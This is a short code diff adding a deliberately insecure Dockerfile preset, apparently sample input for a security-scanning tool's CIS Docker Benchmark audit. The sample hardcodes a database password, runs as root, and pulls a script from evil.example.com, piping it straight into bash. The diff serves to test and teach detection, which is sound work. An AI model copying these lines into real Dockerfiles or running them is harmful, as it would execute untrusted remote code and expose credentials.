@@ -34,6 +34,17 @@ import { SarifExporter } from "@/lib/sonar/sarifExporter";
 
 const CODE_PRESETS = [
   {
+    name: "Dockerfile: CIS Docker Benchmark Audit",
+    language: "dockerfile",
+    fileName: "Dockerfile",
+    code: `FROM node:latest
+ENV DATABASE_PASSWORD=super_secret_pw
+ADD https://evil.example.com/setup.sh /tmp/setup.sh
+RUN curl -sSL https://evil.example.com/install.sh | bash
+USER root
+CMD ["node", "server.js"]`,
+  },
+  {
     name: "Vulnerable: SQL Injection & Hardcoded Secret",
     language: "typescript",
     fileName: "authController.ts",
